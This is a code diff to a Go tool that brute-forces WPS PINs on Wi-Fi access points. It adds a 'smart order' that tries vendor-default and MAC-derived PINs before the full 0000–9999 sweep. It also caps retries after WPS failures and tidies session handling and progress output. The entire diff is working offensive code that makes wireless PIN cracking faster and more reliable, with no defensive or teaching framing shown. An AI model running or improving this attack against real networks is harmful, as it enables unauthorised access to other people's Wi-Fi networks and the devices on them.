@@ -48,7 +48,7 @@ func (b *BruteforceStatus) displayStatus() {
 		v, _ := strconv.Atoi(b.Mask[4:])
 		percentage = ((10000.0 / 11000) + (float64(v) / 11000)) * 100
 	}
-	fmt.Printf("[*] %.2f%% complete @ %s (%.2f seconds/pin)\n", percentage, b.StartTime, avg)
+	ui.Stepf("%.2f%% complete @ %s (%.2f seconds/pin)", percentage, b.StartTime, avg)
 }
 
 func (b *BruteforceStatus) registerAttempt(mask string) {
@@ -69,20 +69,35 @@ func (b *BruteforceStatus) registerAttempt(mask string) {
 // SmartBruteforce runs online PIN bruteforce (with session restore).
 func (c *Companion) SmartBruteforce(bssid, startPin string, delay float64) {
 	var mask string
+	fresh := false // true only for a brand-new sweep (no session, no start PIN)
 	if len(startPin) < 4 {
 		if sess, ok := report.LoadSession(c.sessionsDir, bssid); ok {
-			if strings.ToLower(ui.Readln(fmt.Sprintf("[?] Restore previous session for %s? [n/Y] ", bssid))) != "n" {
+			if strings.ToLower(ui.Readln(ui.Prompt(ui.Ask, fmt.Sprintf("Restore previous session for %s? [n/Y] ", bssid)))) != "n" {
 				mask = sess
 			} else {
 				mask = "0000"
+				fresh = true
 			}
 		} else {
 			mask = "0000"
+			fresh = true
 		}
 	} else if len(startPin) > 7 {
 		mask = startPin[:7]
 	} else {
 		mask = startPin
+	}
+
+	// Smart order: before the blind 0000→9999 sweep, try the vendor-likely and
+	// MAC-derived PINs. On default-PIN APs this wins in a handful of attempts
+	// instead of thousands. Skipped when resuming a session or with a start PIN.
+	if fresh {
+		if c.tryLikelyPins(bssid) {
+			return
+		}
+		if Interrupted() || c.status.Status == "WPS_LOCKED" || c.status.Status == "WPS_TIMEOUT" {
+			return
+		}
 	}
 
 	c.bruteforce = NewBruteforceStatus()
@@ -100,8 +115,18 @@ func (c *Companion) SmartBruteforce(bssid, startPin string, delay float64) {
 	report.SaveSession(c.sessionsDir, bssid, c.bruteforce.Mask)
 }
 
+// maxWpsFailRetries bounds how many times in a row a single PIN is retried
+// after a WPS_FAIL before giving up. Without a cap, a locked or out-of-range AP
+// that always returns WPS_FAIL caused unbounded recursion (and a growing stack)
+// on the same PIN.
+const maxWpsFailRetries = 3
+
 func (c *Companion) firstHalfBruteforce(bssid, fHalf string, delay float64) (string, bool) {
+	fails := 0
 	for {
+		if Interrupted() {
+			return "", false
+		}
 		fv, _ := strconv.Atoi(fHalf)
 		if fv >= 10000 {
 			break
@@ -110,27 +135,34 @@ func (c *Companion) firstHalfBruteforce(bssid, fHalf string, delay float64) (str
 		pin := fmt.Sprintf("%s000%d", fHalf, wps.Checksum(t))
 		c.SingleConnection(bssid, pin, false, false, false, false, false)
 		if c.status.IsFirstHalfValid() {
-			fmt.Println("[+] First half found")
+			ui.Successf("First half found")
 			return fHalf, true
 		} else if c.status.Status == "WPS_FAIL" {
-			fmt.Println("[!] WPS transaction failed, re-trying last pin")
-			return c.firstHalfBruteforce(bssid, fHalf, delay)
+			fails++
+			if fails > maxWpsFailRetries {
+				ui.Failf("Too many WPS failures in a row — aborting (AP may be locked or out of range)")
+				return "", false
+			}
+			ui.Warnf("WPS transaction failed, re-trying last pin (%d/%d)", fails, maxWpsFailRetries)
+			continue // retry the same half, do not advance
 		}
+		fails = 0
 		fHalf = fmt.Sprintf("%04d", fv+1)
 		c.bruteforce.registerAttempt(fHalf)
 		if delay > 0 {
 			time.Sleep(time.Duration(delay * float64(time.Second)))
 		}
-		if Interrupted() {
-			return "", false
-		}
 	}
-	fmt.Println("[-] First half not found")
+	ui.Failf("First half not found")
 	return "", false
 }
 
 func (c *Companion) secondHalfBruteforce(bssid, fHalf, sHalf string, delay float64) (string, bool) {
+	fails := 0
 	for {
+		if Interrupted() {
+			return "", false
+		}
 		sv, _ := strconv.Atoi(sHalf)
 		if sv >= 1000 {
 			break
@@ -141,16 +173,19 @@ func (c *Companion) secondHalfBruteforce(bssid, fHalf, sHalf string, delay float
 		if c.status.LastMMsg > 6 {
 			return pin, true
 		} else if c.status.Status == "WPS_FAIL" {
-			fmt.Println("[!] WPS transaction failed, re-trying last pin")
-			return c.secondHalfBruteforce(bssid, fHalf, sHalf, delay)
+			fails++
+			if fails > maxWpsFailRetries {
+				ui.Failf("Too many WPS failures in a row — aborting (AP may be locked or out of range)")
+				return "", false
+			}
+			ui.Warnf("WPS transaction failed, re-trying last pin (%d/%d)", fails, maxWpsFailRetries)
+			continue // retry the same half, do not advance
 		}
+		fails = 0
 		sHalf = fmt.Sprintf("%03d", sv+1)
 		c.bruteforce.registerAttempt(fHalf + sHalf)
 		if delay > 0 {
 			time.Sleep(time.Duration(delay * float64(time.Second)))
-		}
-		if Interrupted() {
-			return "", false
 		}
 	}
 	return "", false
